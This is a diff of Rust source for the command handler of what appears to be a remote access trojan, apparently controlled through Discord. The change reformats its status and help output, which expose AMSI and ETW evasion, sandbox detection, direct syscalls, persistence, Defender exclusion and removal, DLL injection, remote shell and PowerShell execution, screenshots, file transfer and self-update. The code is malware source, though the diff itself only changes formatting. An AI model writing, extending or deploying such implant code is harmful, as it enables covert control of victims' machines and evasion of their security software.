@@ -20,7 +20,7 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
         "status" => {
             let s = ctx.st.lock().unwrap();
             out.text = format!(
-                "pid {} · up {}s · v{} · auth {} · persist {} · chan `{}`/{} · allow `{}`",
+                "pid {} · up {}s · v{}\nauth {} · persist {} · allow `{}`\nchan `{}` ({})\nelev {} · sandbox {} · mode {} · etw {} · amsi {} · sc {}",
                 std::process::id(),
                 uptime(),
                 VERSION,
@@ -33,28 +33,25 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
                     }
                 }),
                 s.get("persist").unwrap_or_else(|| "?".into()),
+                s.get("allow").unwrap_or_else(|| "all".into()),
                 s.get("chan").unwrap_or_default(),
                 s.get("chan_how").unwrap_or_default(),
-                s.get("allow").unwrap_or_else(|| "all".into())
-            );
-            if let Some(c) = s.get("crash") {
-                out.text.push_str(&format!(" · crash `{c}`"));
-            }
-            if s.get("guild_err").is_some() {
-                out.text.push_str(" · guild:invalid");
-            }
-            if s.get("token_err").is_some() {
-                out.text.push_str(" · token:placeholder");
-            }
-            out.text.push_str(&format!(
-                " · elev:{} · sandbox:{} · mode:{} · etw:{} · amsi:{} · sc:{}",
                 u8::from(is_elevated()),
                 sandbox_score(),
                 if os::persist::is_dll() { "dll" } else { "exe" },
                 u8::from(os::evasion::report().0),
                 u8::from(os::evasion::report().1),
                 u8::from(os::syscalls::direct())
-            ));
+            );
+            if let Some(c) = s.get("crash") {
+                out.text.push_str(&format!("\ncrash `{c}`"));
+            }
+            if s.get("guild_err").is_some() {
+                out.text.push_str("\nguild: invalid");
+            }
+            if s.get("token_err").is_some() {
+                out.text.push_str("\ntoken: placeholder");
+            }
         }
         "ls" | "id" => {
             let s = ctx.st.lock().unwrap();
@@ -67,7 +64,8 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
             );
         }
         "help" => {
-            out.text = "selectors: !ls, !all <cmd>, !sel <node|host> <cmd>, !host <substr> <cmd> | commands: !status !ls !ip !shell <line> !cmd <line> !exec <p> [a] !psh <c> !psh2 <c> !screenshot !get <p> !put <p> !sleep <s> !kill !token [<t>|clear] !guild <id> !chan <id> !allow <id> !deny <id> !update <url> <hmac> !rollback !watchdog [on|system|off] !evasion !clean !defender [status|list|exclude|remove] !inject <pid> <dll> !mods <pid> !uninstall !exit".into();
+            out.text = "selectors\n!ls  !all <cmd>  !sel <node|host> <cmd>  !host <substr> <cmd>\n\ncommands\n!status !ip !shell <line> !cmd <line> !exec <p> [a]\n!psh <c> !psh2 <c> !screenshot !get <p> !put <p>\n!sleep <s> !kill !token [<t>|clear] !guild <id> !chan <id>\n!allow <id> !deny <id> !update <url> <hmac> !rollback\n!watchdog [on|system|off] !evasion !clean\n!defender [status|list|exclude|remove]\n!inject <pid> <dll> !mods <pid> !uninstall !exit"
+                .into();
         }
         "shell" => out = cmd::run_shell(arg),
         "cmd" => out = cmd::run_cmd(arg),
